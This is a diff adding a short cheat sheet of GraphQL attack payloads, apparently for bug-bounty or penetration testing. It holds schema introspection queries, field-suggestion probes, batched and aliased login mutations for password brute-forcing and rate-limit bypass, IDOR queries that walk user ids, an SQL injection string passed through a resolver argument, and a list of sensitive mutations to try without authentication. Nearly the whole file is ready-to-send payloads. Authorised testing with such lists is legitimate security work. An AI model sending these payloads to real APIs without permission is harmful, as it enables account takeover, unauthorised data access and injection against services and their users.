@@ -1,0 +1,33 @@
+# GraphQL Attack Payloads
+# Endpoints: /graphql /api/graphql /v1/graphql /graphql/console /graphiql /playground
+
+# ── Introspection (dump the whole schema) ─────────────────────────────────────
+{"query":"{__schema{types{name fields{name args{name type{name}}}}}}"}
+# Full introspection query:
+{"query":"query IntrospectionQuery{__schema{queryType{name}mutationType{name}types{...FullType}}}fragment FullType on __Type{kind name fields(includeDeprecated:true){name args{...InputValue}type{...TypeRef}}}fragment InputValue on __InputValue{name type{...TypeRef}}fragment TypeRef on __Type{kind name ofType{kind name}}"}
+
+# ── Introspection disabled? probe field suggestions (error-leak) ─────────────
+{"query":"{__typename}"}
+{"query":"{user{idd}}"}          # typo → "Did you mean 'id'?" leaks fields
+
+# ── Batching (brute-force / rate-limit bypass — array of ops) ─────────────────
+[{"query":"mutation{login(user:\"a\",pass:\"1\"){token}}"},{"query":"mutation{login(user:\"a\",pass:\"2\"){token}}"}]
+# Aliased batching in one query (single request, many attempts):
+{"query":"mutation{a:login(user:\"x\",pass:\"1\"){ok} b:login(user:\"x\",pass:\"2\"){ok}}"}
+
+# ── IDOR / BOLA via node() and direct id args ────────────────────────────────
+{"query":"{user(id:1){email role}}"}
+{"query":"{user(id:2){email role}}"}
+{"query":"{node(id:\"VXNlcjox\"){... on User{email}}}"}
+
+# ── Injection sinks reached through args ──────────────────────────────────────
+{"query":"{user(id:\"1 OR 1=1\"){email}}"}          # SQLi through resolver
+{"query":"{search(q:\"'\"){id}}"}
+
+# ── DoS vectors (OUT OF SCOPE on most programs unless explicitly allowed) ─────
+# Deeply nested circular query / alias amplification — do NOT run on prod.
+
+# ── Mutations worth enumerating (from schema) ─────────────────────────────────
+# createUser, updateUser, deleteUser, resetPassword, setRole, inviteMember,
+# updatePayment — test each UNAUTHENTICATED and as a low-priv user (the bug is
+# the exposed/authz-missing mutation, not introspection itself).
